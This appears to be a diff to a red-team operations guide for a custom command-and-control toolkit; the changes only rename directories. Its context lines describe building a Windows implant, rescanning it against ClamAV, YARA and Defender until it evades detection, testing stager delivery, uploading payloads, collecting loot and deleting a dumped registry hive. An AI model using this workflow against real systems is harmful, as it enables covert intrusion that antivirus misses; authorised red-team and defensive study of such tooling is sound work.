@@ -25,7 +25,7 @@ Phase 7: Cleanup             Kill implants, tear down infrastructure
 Jebat needs TLS certs for the HTTPS listener. Skip this step if you already have certs or are using plain HTTP for lab testing.
 
 ```bash
-cd jebat
+cd jebat-panglima
 openssl req -x509 -newkey rsa:2048 \
     -keyout config/key.pem \
     -out config/cert.pem \
@@ -36,7 +36,7 @@ For lab/dev testing, omit `tls_cert` and `tls_key` from the config — Jebat fal
 
 ### 1.2 Configure Jebat
 
-Edit `jebat/config/jebat.toml`:
+Edit `jebat-panglima/config/jebat.toml`:
 
 ```toml
 [server]
@@ -81,7 +81,7 @@ rc4_key = "aabbccddee112233"
 ### 1.3 Start Jebat
 
 ```bash
-cd jebat
+cd jebat-panglima
 ./target/release/jebat init-db    # first run only
 ./target/release/jebat serve -c config/jebat.toml
 ```
@@ -96,7 +96,7 @@ Web UI: `https://127.0.0.1:9090` — login with `admin` / `admin`.
 
 ### 1.4 Configure Kasturi
 
-Edit `kasturi/config/kasturi.toml`:
+Edit `kasturi-laksamana/config/kasturi.toml`:
 
 ```toml
 [server]
@@ -121,7 +121,7 @@ Key settings:
 ### 1.5 Start Kasturi
 
 ```bash
-cd kasturi
+cd kasturi-laksamana
 ./target/release/kasturi init-db    # first run only
 ./target/release/kasturi serve -c config/kasturi.toml
 ```
@@ -150,13 +150,13 @@ If Jebat and Kasturi run on the same machine, use different ports. If behind NAT
 From your Linux attack machine:
 
 ```bash
-cd badang
+cd badang-pahlawan
 cargo build --release --target x86_64-pc-windows-gnu --bin badang-cli
 ```
 
 Output: `target/x86_64-pc-windows-gnu/release/badang-cli.exe` (~623KB)
 
-Use `badang-cli` (not `badang`) — the CLI binary has minimal DLL dependencies (kernel32, msvcrt, ntdll, wininet). The GUI binary requires OpenGL/GDI and won't run headless.
+Use `badang-cli` (not `badang-pahlawan`) — the CLI binary has minimal DLL dependencies (kernel32, msvcrt, ntdll, wininet). The GUI binary requires OpenGL/GDI and won't run headless.
 
 ### 2.2 Verify the Binary
 
@@ -177,8 +177,8 @@ Never send an untested binary. Tuah catches AV detections and broken beacons bef
 ### 3.1 Quick AV Scan
 
 ```bash
-cd tuah
-./target/release/tuah scan ../badang/target/x86_64-pc-windows-gnu/release/badang-cli.exe
+cd tuah-bendahara
+./target/release/tuah scan ../badang-pahlawan/target/x86_64-pc-windows-gnu/release/badang-cli.exe
 ```
 
 Scans with ClamAV + YARA + Windows Defender (mpengine.dll). If anything flags it, go back and adjust evasion before proceeding.
@@ -188,7 +188,7 @@ Scans with ClamAV + YARA + Windows Defender (mpengine.dll). If anything flags it
 Requires Jebat running. Tuah launches the binary in a Docker sandbox (Wine), waits for it to beacon to Jebat, and queues a shell task to verify the full chain.
 
 ```bash
-./target/release/tuah test ../badang/target/x86_64-pc-windows-gnu/release/badang-cli.exe
+./target/release/tuah test ../badang-pahlawan/target/x86_64-pc-windows-gnu/release/badang-cli.exe
 ```
 
 Expected output for a working binary:
@@ -206,7 +206,7 @@ Expected output for a working binary:
 Tests the full delivery chain: upload to Kasturi → generate stager → sandbox downloads via stager → execute → verify Jebat beacon.
 
 ```bash
-./target/release/tuah chain ../badang/target/x86_64-pc-windows-gnu/release/badang-cli.exe
+./target/release/tuah chain ../badang-pahlawan/target/x86_64-pc-windows-gnu/release/badang-cli.exe
 ```
 
 This is the closest simulation to what happens during the actual engagement. If the chain passes, the binary is ready for delivery.
@@ -216,7 +216,7 @@ This is the closest simulation to what happens during the actual engagement. If 
 If you've built several variants (different evasion configs, payload types), scan them all at once:
 
 ```bash
-./target/release/tuah inspect ../badang/target/x86_64-pc-windows-gnu/release/
+./target/release/tuah inspect ../badang-pahlawan/target/x86_64-pc-windows-gnu/release/
 ```
 
 Classifies each file (PE, DLL, shellcode, script) and scans all with three engines in one pass.
@@ -237,7 +237,7 @@ TOKEN=$(curl -s -X POST http://localhost:8080/api/auth/login \
 
 curl -s -X POST "http://localhost:8080/api/payloads/upload-raw?filename=badang-cli.exe" \
     -H "Authorization: Bearer $TOKEN" \
-    --data-binary @../badang/target/x86_64-pc-windows-gnu/release/badang-cli.exe
+    --data-binary @../badang-pahlawan/target/x86_64-pc-windows-gnu/release/badang-cli.exe
 ```
 
 Or use the web UI: Payloads → Upload.
@@ -362,7 +362,7 @@ Watch for new implants:
 
 **CLI:**
 ```bash
-cd jebat
+cd jebat-panglima
 cargo run --bin jebat-cli -- shell --server https://127.0.0.1:9090
 jebat> implants
 ```
@@ -572,8 +572,8 @@ del C:\Temp\sys.hiv
 
 ```bash
 # Stop Jebat and Kasturi (Ctrl+C or kill)
-pkill -f "jebat serve"
-pkill -f "kasturi serve"
+pkill -f "jebat-panglima serve"
+pkill -f "kasturi-laksamana serve"
 ```
 
 Export loot and campaign data before destroying infrastructure:
@@ -625,7 +625,7 @@ badang-cli comms --host 10.0.0.1 --comms-key aabbccddee112233 --interval 5000 --
 
 ### Implant Build Profiles
 
-Pre-built profiles in `jebat/config/profiles/`:
+Pre-built profiles in `jebat-panglima/config/profiles/`:
 
 | Profile | Interval | Channel | Evasion | Use Case |
 |---------|----------|---------|---------|----------|
@@ -667,7 +667,7 @@ Pre-built profiles in `jebat/config/profiles/`:
 
 ### AV detection
 
-1. Run `tuah scan` to identify which engine flags the binary.
+1. Run `tuah-bendahara scan` to identify which engine flags the binary.
 2. Check ClamAV signature name — may be a generic heuristic or a specific signature.
 3. Rebuild with different string obfuscation seeds or evasion configuration.
 4. Re-scan until clean, then proceed.
